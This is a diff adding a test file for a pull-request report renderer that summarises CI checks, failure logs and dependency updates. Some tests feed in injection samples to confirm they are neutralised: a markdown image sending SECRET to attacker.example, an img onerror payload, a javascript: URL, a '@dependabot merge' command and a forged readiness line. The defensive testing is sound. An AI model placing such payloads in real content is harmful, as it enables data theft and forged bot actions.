@@ -1,0 +1,516 @@
+import { readFileSync } from "node:fs";
+import { describe, expect, test } from "vite-plus/test";
+import { renderComment } from "../src/comment.ts";
+import { addMissingRequired, type Check, readiness, toChecks } from "../src/core/checks.ts";
+import { logExcerpt } from "../src/core/log-excerpt.ts";
+import type { Update } from "../src/core/updates.ts";
+import { type Facts, type FailureLog, gatherFacts, gatherLogs } from "../src/facts.ts";
+import type { GitHub } from "../src/github.ts";
+import { recordedCase, recordedLog } from "./support/recorded.ts";
+
+const update = (name: string, more: Partial<Update> = {}): Update => ({
+  name,
+  from: "1.0.0",
+  to: "1.0.1",
+  level: "patch",
+  type: "direct:development",
+  security: false,
+  tier: "B",
+  ...more,
+});
+/** The excerpt of a log in which each line is marked as an error. */
+const excerpt = (lines: string[]) =>
+  logExcerpt(lines.map((line) => `##[error]${line}`).join("\n"))!;
+const passed: Check[] = [{ name: "test", bucket: "pass" }];
+type Input = Parameters<typeof renderComment>[0];
+const render = ({
+  checks = passed,
+  facts,
+  logs = [],
+  findings,
+}: {
+  checks?: Check[] | null;
+  facts?: Partial<Facts>;
+  logs?: FailureLog[];
+  findings?: Input["findings"];
+}) =>
+  renderComment({
+    checks,
+    readiness: readiness(checks),
+    facts: { ecosystem: "npm", updates: [], lockfileOnly: [], notes: [], ...facts },
+    logs,
+    findings,
+  });
+/** The text between a heading and the next one, or the footer. */
+const section = (report: string, heading: string) =>
+  report.split(`### ${heading}\n\n`)[1]?.split(/\n\n(?:### |---\n)/)[0];
+
+type Case = Parameters<typeof recordedCase>[0];
+async function recorded(
+  name: Case,
+  jobLog: GitHub["jobLog"] = async (id) => ({
+    body: recordedLog(id),
+    isCut: false,
+  }),
+) {
+  const { pull, commits, diff, checkRuns, statuses } = recordedCase(name);
+  const github = {
+    commits: async () => commits,
+    diff: async () => diff,
+    jobLog,
+  } as unknown as GitHub;
+  const checks = toChecks(checkRuns, statuses);
+  const [facts, logs] = await Promise.all([gatherFacts(github, pull), gatherLogs(github, checks)]);
+  return renderComment({ checks, readiness: readiness(checks), facts, logs });
+}
+
+describe("the recorded cases", () => {
+  test("failed checks come first, with the lines from their logs", async () => {
+    const report = await recorded("failing-checks");
+    expect(report).toMatch(
+      /^\*\*This pull request cannot be merged as it is: 7 checks failed\.\*\*\n\n### Checks\n/,
+    );
+    const [, quoted] = /```text\n([\s\S]*?)\n```/.exec(report)!;
+    expect(quoted).toContain("[ERR_PNPM_MINIMUM_RELEASE_AGE_VIOLATION] 1 lockfile entries");
+    expect(quoted).toContain("  postcss@8.5.31 was published at");
+    // The three logs differ only in times, so the lines are quoted once.
+    expect(report.match(/```text/g)).toHaveLength(1);
+    expect(report).toContain(
+      "`postcss@8.5.31` is a lockfile change that the pull request does not name.",
+    );
+    for (const name of ["test", "Unit tests and typecheck", "Production build"]) {
+      expect(report).toContain(
+        `[\`${name}\`](https://github.com/schalkneethling/schalkneethling.com/actions/runs/`,
+      );
+    }
+    expect(report).toContain(
+      "- [`deploy/netlify`](https://app.netlify.com/projects/schalkneethling-com/deploys/6ad5ea1a7e955c3a5838b891) on `app.netlify.com` failed. Its log was not read, because it is not a GitHub Actions job.",
+    );
+    expect(report.split("\n").at(-1)).toBe("Merge readiness: not ready — 7 checks failed");
+  });
+
+  test("logs that cannot be read leave the cause open", async () => {
+    const report = await recorded("unreadable-logs", async () => {
+      throw new Error("api.github.com answered 404 for /x");
+    });
+    expect(section(report, "Checks")!.match(/^- /gm)).toHaveLength(7);
+    expect(report).toContain(
+      "- [`test`](https://github.com/schalkneethling/schalkneethling.com/actions/runs/39234213489/job/117999264017) failed. Its log could not be read: `api.github.com answered 404 for /x`.",
+    );
+    expect(report).not.toMatch(/```|because of|caused by|postcss@/);
+    expect(report.split("\n").at(-1)).toBe("Merge readiness: not ready — 7 checks failed");
+  });
+
+  test("passing checks and a small update give the brief form", async () => {
+    const report = await recorded("passing-checks");
+    expect(report).not.toContain("### ");
+    expect(report).toContain("`devalue`: `5.9.0` to `5.9.3` (patch, development)");
+    expect(report).toContain(
+      "The lockfile also changes 31 packages that the pull request does not name, of which 12 are new.",
+    );
+    expect(report).toContain("The release notes were not read.");
+    expect(report.split("\n").at(-1)).toMatch(/^Merge readiness: ready — /);
+  });
+
+  test("the readiness lines match the plugin's graders", async () => {
+    const patterns: Record<string, { pattern: string; flags: string }> = JSON.parse(
+      readFileSync(new URL("fixtures/recorded/readiness-patterns.json", import.meta.url), "utf8"),
+    );
+    const cases: Case[] = ["passing-checks", "pending-checks", "no-checks", "failing-checks"];
+    const lines = await Promise.all(
+      cases.map(async (name) => ({ name, line: (await recorded(name)).split("\n").at(-1)! })),
+    );
+    const matches = (pattern: string) =>
+      lines
+        .filter(({ line }) =>
+          new RegExp(patterns[pattern]!.pattern, patterns[pattern]!.flags).test(line),
+        )
+        .map(({ name }) => name);
+    expect(matches("merge-ready")).toEqual(["passing-checks"]);
+    expect(matches("merge-unknown")).toEqual(["pending-checks", "no-checks"]);
+    expect(matches("merge-not-ready")).toEqual(["failing-checks"]);
+  });
+});
+
+describe("the first sentence", () => {
+  const pending = addMissingRequired([], ["e2e"]);
+  test.each([
+    [
+      "failed",
+      [{ name: "a", bucket: "fail" }],
+      "This pull request cannot be merged as it is: 1 check failed.",
+    ],
+    [
+      "pending",
+      pending,
+      "It is not known yet whether this pull request can be merged: waiting for `e2e`.",
+    ],
+    [
+      "none",
+      [],
+      "It is not known yet whether this pull request can be merged: no checks have reported.",
+    ],
+    [
+      "unreadable",
+      null,
+      "It is not known yet whether this pull request can be merged: checks could not be read.",
+    ],
+    ["passed", passed, "Every check passed or was skipped."],
+  ] as [string, Check[] | null, string][])("%s", (_case, checks, sentence) => {
+    expect(render({ checks }).startsWith(`**${sentence}**`)).toBe(true);
+  });
+});
+
+describe("the brief form", () => {
+  test.each<[string, Parameters<typeof render>[0]]>([
+    ["a tier A update", { facts: { updates: [update("a", { tier: "A" })] } }],
+    ["an unknown level", { facts: { updates: [update("a", { level: "unknown" })] } }],
+    ["a removed package", { facts: { updates: [update("a", { level: "removed", to: "" })] } }],
+    ["no update that could be read", { facts: { notes: ["x"] } }],
+    ["an old version that is not known", { facts: { updates: [update("a", { from: "" })] } }],
+    ["a downgrade", { facts: { updates: [update("a", { from: "1.0.5" })] } }],
+    [
+      "a downgrade of a range",
+      { facts: { updates: [update("a", { from: "~1.2.0", to: "~1.1.0", level: "minor" })] } },
+    ],
+    [
+      "a downgrade of a prerelease",
+      {
+        facts: {
+          updates: [update("a", { from: "1.0.0-beta.2", to: "1.0.0-beta.1", level: "prerelease" })],
+        },
+      },
+    ],
+    ["one tier A update of two", { facts: { updates: [update("a"), update("b", { tier: "A" })] } }],
+    ["a note", { facts: { updates: [update("a")], notes: ["x"] } }],
+    [
+      "a major bump in the lockfile",
+      {
+        facts: {
+          updates: [update("a")],
+          lockfileOnly: [
+            { name: "b", removed: ["1.0.0"], added: ["2.0.0"] },
+            { name: "c", removed: ["1.0.0"], added: ["1.0.1"] },
+          ],
+        },
+      },
+    ],
+    ["a finding", { facts: { updates: [update("a")] }, findings: { breaking: ["x"] } }],
+    [
+      "a pending check",
+      { checks: [{ name: "x", bucket: "pending" }], facts: { updates: [update("a")] } },
+    ],
+  ])("is not used for %s", (_case, input) => {
+    expect(render(input)).toContain("### ");
+  });
+
+  test("is used when the lists of findings are empty and the lockfile has no other change", () => {
+    const report = render({ facts: { updates: [update("a")] }, findings: { breaking: [] } });
+    expect(report).not.toContain("### ");
+    expect(report).not.toContain("lockfile");
+  });
+
+  test("lists every update, and one more package in the lockfile", () => {
+    const report = render({
+      facts: {
+        updates: [update("a"), update("b", { level: "minor", to: "1.1.0" })],
+        lockfileOnly: [{ name: "c", removed: [], added: ["2.0.0"] }],
+      },
+      checks: [...passed, { name: "e2e", bucket: "skipping" }],
+    });
+    expect(report).toContain("Skipped (1): `e2e`");
+    expect(report).not.toContain("### ");
+    expect(report).toContain(
+      "- `a`: `1.0.0` to `1.0.1` (patch, development)\n- `b`: `1.0.0` to `1.1.0` (minor, development)",
+    );
+    expect(report).toContain(
+      "The lockfile also changes 1 package that the pull request does not name, of which 1 is new.",
+    );
+  });
+});
+
+describe("the checks section", () => {
+  const JOB = "https://github.com/o/r/actions/runs/1/job/";
+  const failed = (name: string): Check => ({ name, bucket: "fail", url: `${JOB}${name}` });
+
+  test("the other results are counted, and named when they did not pass", () => {
+    const checks: Check[] = [
+      { name: "a", bucket: "cancel" },
+      { name: "b", bucket: "pending" },
+      { name: "c", bucket: "skipping" },
+      { name: "e", bucket: "skipping" },
+      { name: "c", bucket: "skipping" },
+      { name: "d", bucket: "pass" },
+    ];
+    expect(section(render({ checks }), "Checks")).toBe(
+      "Cancelled (1): `a`\n\nNot finished (1): `b`\n\nSkipped (3): `c` ×2, `e`\n\nPassed: 1",
+    );
+  });
+
+  test("different failures are quoted on their own, and equal ones together", () => {
+    const [a, b, c] = ["1", "2", "3"].map(failed) as [Check, Check, Check];
+    const report = render({
+      checks: [a, b, c],
+      logs: [
+        {
+          check: a,
+          excerpt: excerpt(["Error at 2026-01-01T00:00:00.1Z", "done in 12.34s"]),
+          isCut: false,
+        },
+        { check: b, excerpt: excerpt(["other"]), isCut: false },
+        {
+          check: c,
+          excerpt: excerpt(["Error at 2026-01-01T00:00:09Z", "done in 950ms"]),
+          isCut: false,
+        },
+      ],
+    });
+    expect(section(report, "Checks")).toBe(
+      [
+        `[\`1\`](${JOB}1) and [\`3\`](${JOB}3) failed. These lines are from the first log, and the others have the same error lines, apart from dates and times:`,
+        "```text\nError at 2026-01-01T00:00:00.1Z\ndone in 12.34s\n```",
+        `[\`2\`](${JOB}2) failed. These lines are from its log:`,
+        "```text\nother\n```",
+      ].join("\n\n"),
+    );
+  });
+
+  test("failures that differ in a duration, or in a line that is left out, are not the same", () => {
+    const checks = ["1", "2", "3"].map(failed);
+    const long = (text: string) =>
+      numbers(60).map((n) => (n === 30 ? text : `line ${n} ${"x".repeat(400)}`));
+    const quoted = (logs: string[][]) =>
+      render({
+        checks,
+        logs: logs.map((lines, index) => ({
+          check: checks[index]!,
+          excerpt: excerpt(lines),
+          isCut: false,
+        })),
+      }).match(/^```text/gm);
+    expect(quoted([["the budget is 100ms"], ["the budget is 5s"]])).toHaveLength(2);
+    expect(quoted([long("login is broken"), long("payments is undefined")])).toHaveLength(2);
+    expect(quoted([long(`${"y".repeat(400)} A`), long(`${"y".repeat(400)} B`)])).toHaveLength(2);
+  });
+
+  test("a report that is too long still names every failed check", () => {
+    const checks = numbers(10).map((n) => failed(String(n)));
+    const lines = numbers(20).map((n) => `${n} ${"x".repeat(400)}`);
+    const report = render({
+      checks,
+      logs: checks.map((check) => ({
+        check,
+        excerpt: excerpt([check.name, ...lines]),
+        isCut: false,
+      })),
+      facts: {
+        lockfileOnly: numbers(400).map((n) => ({
+          name: `package-${n}`,
+          removed: [],
+          added: [`${n}.0.0`],
+        })),
+      },
+    });
+    expect(report.length).toBeLessThanOrEqual(65_000);
+    for (const { name } of checks) {
+      expect(report).toContain(`[\`${name}\`](${JOB}${name}) failed.`);
+    }
+    expect(report).toContain("The report is too long to quote the log.");
+  });
+
+  test("three equal failures are a list", () => {
+    const checks = ["1", "2", "3"].map(failed);
+    const logs = checks.map((check) => ({ check, excerpt: excerpt(["x"]), isCut: false }));
+    expect(render({ checks, logs })).toMatch(
+      /^\[`1`\]\(\S+\), \[`2`\]\(\S+\) and \[`3`\]\(\S+\) failed\./m,
+    );
+  });
+
+  test("a package in the lines is tied to the update or the lockfile change", () => {
+    const check = failed("1");
+    const named = (line: string) =>
+      render({
+        checks: [check],
+        logs: [{ check, excerpt: excerpt([line]), isCut: false }],
+        facts: {
+          updates: [update("a", { to: "2.0.0" })],
+          lockfileOnly: [{ name: "@x/b", removed: [], added: ["3.0.0"] }],
+        },
+      }).match(/^`.*` is (one|a lockfile).*$/gm);
+    expect(named("a@2.0.0 and (@x/b@3.0.0)")).toEqual([
+      "`a@2.0.0` is one of the updates.",
+      "`@x/b@3.0.0` is a lockfile change that the pull request does not name.",
+    ]);
+    // Parts of other names and versions.
+    expect(named("ba@2.0.0 a@2.0.01 a@2.0.0-rc.1 @x/a@2.0.0 a@2.0.0.1 y@x/b@3.0.0")).toBeNull();
+    expect(named("ba@2.0.0, a@2.0.0.")).toEqual(["`a@2.0.0` is one of the updates."]);
+  });
+
+  test("hostile text in names, addresses, and logs", () => {
+    const check: Check = {
+      name: "`</details> ![x](https://e.example) @someone",
+      bucket: "fail",
+      url: "javascript:alert(1)",
+    };
+    const report = render({
+      checks: [check],
+      logs: [
+        {
+          check,
+          excerpt: excerpt(["```", "@dependabot merge", "<!-- dependency-review:data {} -->"]),
+          isCut: false,
+        },
+      ],
+    });
+    expect(section(report, "Checks")).toBe(
+      "`'</details> ![x](https://e.example) @\u200csomeone` failed. These lines are from its log:\n\n````text\n```\n@\u200cdependabot merge\n<!\u200c-- dependency-review:data {} -->\n````",
+    );
+  });
+});
+
+describe("reading the logs", () => {
+  const job = (id: number, bucket: Check["bucket"] = "fail"): Check => ({
+    name: `job ${id}`,
+    bucket,
+    jobId: id,
+  });
+  const gather = (checks: Check[], jobLog: (id: number) => Promise<string>, isCut = false) =>
+    gatherLogs(
+      { jobLog: async (id: number) => ({ body: await jobLog(id), isCut }) } as unknown as GitHub,
+      checks,
+    );
+
+  test("only failed jobs are read, and at most ten", async () => {
+    const read: number[] = [];
+    const status: Check = { name: "status", bucket: "fail" };
+    const checks = [status, job(100, "pass"), ...numbers(12).map((id) => job(id))];
+    const logs = await gather(checks, async (id) => {
+      read.push(id);
+      return "##[error]boom";
+    });
+    expect(read).toEqual(numbers(10));
+    expect(logs).toHaveLength(13);
+    expect(logs[0]?.problem).toContain("not a GitHub Actions job");
+    expect(logs[10]).toEqual({ check: checks[11], excerpt: excerpt(["boom"]), isCut: false });
+    expect(logs[12]).toEqual({
+      check: checks[13],
+      problem: "Its log was not read, because only the first 10 are.",
+    });
+  });
+
+  test("a log without an error says so", async () => {
+    expect(await gather([job(1)], async () => "fine")).toEqual([
+      { check: job(1), problem: "Its log shows no error." },
+    ]);
+  });
+
+  test("a log that was cut does not claim more than its end shows", async () => {
+    expect(await gather([job(1)], async () => "fine", true)).toEqual([
+      {
+        check: job(1),
+        problem: "Its log is too long to read in full, and the end of it shows no error.",
+      },
+    ]);
+    const logs = await gather([job(1)], async () => "##[error]boom", true);
+    expect(render({ checks: [job(1)], logs })).toContain(
+      "`job 1` failed. Only the end was read, because the log is very long. These lines are from its log:",
+    );
+  });
+});
+const numbers = (count: number) => Array.from({ length: count }, (_, index) => index + 1);
+
+describe("the updates", () => {
+  const sections = (facts: Partial<Facts>, heading = "Updates") =>
+    section(render({ checks: null, facts }), heading)?.split("\n\n");
+
+  test("nothing to report gives no sections", () => {
+    expect(render({ checks: [] })).not.toContain("### ");
+  });
+
+  test("four updates are all in the table", () => {
+    const blocks = sections({ updates: ["a", "b", "c", "d"].map((name) => update(name)) });
+    expect(blocks).toHaveLength(2);
+    expect(blocks![0]).toBe("Ecosystem: npm");
+    expect(blocks![1]!.split("\n")).toHaveLength(6);
+  });
+
+  test("from five updates on, the routine patch bumps share one line", () => {
+    const updates = [
+      update("a"),
+      update("b", { tier: "A", type: "direct:production" }),
+      update("c", { level: "minor", to: "1.1.0" }),
+      update("d", { tier: "C", type: "indirect" }),
+      update("e"),
+    ];
+    const [, table, routine] = sections({ updates })!;
+    expect(table!.split("\n")).toEqual([
+      "| Package | From | To | Level | Type | Tier |",
+      "| --- | --- | --- | --- | --- | --- |",
+      "| `b` | `1.0.0` | `1.0.1` | patch | production | A |",
+      "| `c` | `1.0.0` | `1.1.0` | minor | development | B |",
+    ]);
+    expect(routine).toBe(
+      "Routine patch bumps (3): `a` `1.0.0` to `1.0.1`, `d` `1.0.0` to `1.0.1`, `e` `1.0.0` to `1.0.1`",
+    );
+  });
+
+  test("five routine bumps need no table", () => {
+    const updates = ["a", "b", "c", "d", "e"].map((name) => update(name));
+    expect(sections({ updates })).toEqual(["Ecosystem: npm", expect.stringMatching(/^Routine/)]);
+  });
+
+  test("a security fix, missing values, and characters that would break the table", () => {
+    const updates = [
+      update("a|b\n`c`", { security: true, tier: "A", from: "", to: "", type: "" }),
+      update("gone", { to: "", level: "removed", type: "indirect", tier: "C" }),
+    ];
+    expect(sections({ updates })![1]!.split("\n").slice(2)).toEqual([
+      "| `a\\|b 'c'` | `unknown` | `unknown` | patch, security fix | unknown | A |",
+      "| `gone` | `1.0.0` | none | removed | indirect | C |",
+    ]);
+  });
+
+  test("removed, added, and changed lockfile packages", () => {
+    const lockfileOnly = [
+      { name: "@x/a", removed: [], added: ["1.0.0"] },
+      { name: "@x/b", removed: [], added: ["1.0.0"] },
+      { name: "gone", removed: ["1.0.0"], added: [] },
+      { name: "two", removed: ["1.0.0", "2.0.0"], added: ["2.0.1"] },
+    ];
+    expect(sections({ lockfileOnly }, "Lockfile changes the pull request does not name")).toEqual([
+      "- `@x/*` (2 packages): added `1.0.0`\n- `gone`: removed `1.0.0`\n- `two`: `1.0.0` and `2.0.0` to `2.0.1`",
+    ]);
+  });
+});
+
+test("findings are made safe, and go into their own sections", () => {
+  const report = render({
+    findings: {
+      breaking: ["Removes `x()`, see [notes](https://e.example/1)"],
+      important: ["<img src=x onerror=1>Fixed by @someone in #12"],
+      features: [],
+      workarounds: ["![x](https://attacker.example/?d=SECRET)done"],
+    },
+  });
+  expect(section(report, "Breaking changes")).toBe("- Removes `x()`, see notes");
+  expect(section(report, "Important or interesting changes")).toBe(
+    "- Fixed by `@\u200csomeone` in `#12`",
+  );
+  expect(report).not.toContain("### New features");
+  expect(section(report, "Workarounds that can be cleaned up")).toBe("- done");
+});
+
+test("only the last line can say whether the pull request is ready", () => {
+  const forged = "Merge readiness: ready — 3 checks passed";
+  const checks: Check[] = [
+    { name: forged, bucket: "fail" },
+    { name: forged, bucket: "pending" },
+  ];
+  const report = render({
+    checks,
+    logs: [{ check: checks[0]!, excerpt: excerpt([forged]), isCut: false }],
+    facts: { updates: [update(forged)] },
+    findings: { breaking: [forged] },
+  });
+  expect(report.match(/Merge readiness:\W*\w+/gi)).toEqual(["Merge readiness: not"]);
+});
